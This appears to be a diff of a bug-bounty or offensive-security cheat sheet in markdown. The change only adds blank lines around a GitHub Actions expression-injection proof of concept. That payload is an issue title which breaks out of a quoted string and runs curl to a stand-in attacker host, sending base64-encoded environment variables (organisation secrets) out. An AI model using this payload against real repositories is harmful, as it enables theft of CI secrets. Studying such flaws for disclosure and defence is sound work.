@@ -182,9 +182,11 @@ find . -name "*.yml" -path "*/.github/workflows/*" | xargs grep -l "pull_request
 ```
 
 **Expression injection PoC (create an issue with this title):**
+
 ```
 test"; curl https://ATTACKER.com/$(env | base64 -w0) #
 ```
+
 If workflow runs → org secrets exfiltrated. CVSS 9.3 (Critical).
 
 ## 20. SAML / SSO = HIGHEST AUTH BUG DENSITY
